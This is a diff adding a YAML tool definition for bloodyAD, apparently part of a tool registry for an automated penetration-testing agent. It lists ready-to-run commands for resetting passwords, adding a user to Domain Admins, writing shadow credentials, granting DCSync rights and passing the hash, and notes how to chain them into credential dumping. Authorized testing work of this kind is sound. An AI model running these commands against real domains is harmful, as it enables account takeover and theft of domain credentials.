@@ -1,0 +1,47 @@
+name: bloodyAD
+purpose: bloodyAD — Active Directory privilege-escalation framework that performs targeted LDAP(S) calls against a domain controller to read and abuse AD rights (change passwords, add group members, grant DCSync, write shadow credentials / msDS-KeyCredentialLink, toggle UAC flags, set object owners/ACLs).
+binary: bloodyad
+install: "sudo apt install bloodyad   (Kali repo — puts `bloodyad` on PATH; or `pipx install bloodyAD`, whose entry point is capitalised `bloodyAD`)"
+platform: cross-platform
+tier: 2
+invocations:
+  - description: Enumerate domain objects (sanity-check auth + reachability)
+    template: "bloodyad --host {dc_ip} -d {domain} -u {user} -p {password} get children"
+    example: "bloodyad --host 10.0.0.10 -d corp.local -u svc -p 'Passw0rd!' get children --otype computer"
+  - description: List objects the current principal can write to (find the escalation edge)
+    template: "bloodyad --host {dc_ip} -d {domain} -u {user} -p {password} get writable"
+    example: "bloodyad --host 10.0.0.10 -d corp.local -u svc -p 'Passw0rd!' get writable"
+  - description: Reset a target account's password (requires write/reset right)
+    template: "bloodyad --host {dc_ip} -d {domain} -u {user} -p {password} set password {target_sam} {new_password}"
+    example: "bloodyad --host 10.0.0.10 -d corp.local -u svc -p 'Passw0rd!' set password victim 'N3wP@ss!'"
+  - description: Add a member to a group (e.g. escalate into Domain Admins)
+    template: "bloodyad --host {dc_ip} -d {domain} -u {user} -p {password} add groupMember {group} {member}"
+    example: "bloodyad --host 10.0.0.10 -d corp.local -u svc -p 'Passw0rd!' add groupMember 'Domain Admins' svc"
+  - description: Write shadow credentials to a target (abuse GenericWrite → get a TGT)
+    template: "bloodyad --host {dc_ip} -d {domain} -u {user} -p {password} add shadowCredentials {target_sam}"
+    example: "bloodyad --host 10.0.0.10 -d corp.local -u svc -p 'Passw0rd!' add shadowCredentials DC01$"
+  - description: Grant DCSync (DS-Replication-Get-Changes*) to a trustee
+    template: "bloodyad --host {dc_ip} -d {domain} -u {user} -p {password} add dcsync {trustee}"
+    example: "bloodyad --host 10.0.0.10 -d corp.local -u svc -p 'Passw0rd!' add dcsync svc"
+  - description: Pass-the-hash authentication (LMHASH:NTHASH in place of the password)
+    template: "bloodyad --host {dc_ip} -d {domain} -u {user} -p {lm_nt_hash} get writable"
+    example: "bloodyad --host 10.0.0.10 -d corp.local -u svc -p :31d6cfe0d16ae931b73c59d7e0c089c0 get writable"
+output_parsing: |
+  Plain-text result of the requested LDAP action on stdout. `get` commands print attribute/
+  value lines (or object DNs); `set`/`add`/`remove` print a short success line (e.g.
+  "[+] <member> added to <group>") or an LDAP error (insufficientAccessRights, constraint
+  violation, entryAlreadyExists). A non-zero exit / bind error usually means bad creds, wrong
+  --host, Kerberos/clock skew, or LDAPS/channel-binding enforcement.
+notes: |
+  AUTHENTICATED + ACTIVE — needs valid domain credentials and contacts the DC over LDAP(S)
+  (389/636). Many actions are STATE-CHANGING on the target directory (new group members, reset
+  passwords, granted rights) — only run inside engagement authorization / rules of engagement and
+  record every change so it can be reverted. Auth methods: password, pass-the-hash (-p LM:NT),
+  Kerberos (-k), or certificate (-c key:cert) for Schannel/PKINIT; SOCKS-proxy compatible for
+  pivoted runs. Pairs with: BloodHound/adwshound to find the writable edge, then bloodyAD to
+  abuse it; granted DCSync → impacket secretsdump; shadowCredentials → a TGT for crackmapexec.
+attack_technique_ids:
+  - T1098       # Account Manipulation (group members, UAC flags, ACLs)
+  - T1484.001   # Domain Policy Modification: Group Policy Modification
+  - T1003.006   # OS Credential Dumping: DCSync (granting replication rights)
+  - T1556       # Modify Authentication Process (shadow credentials / key trust)
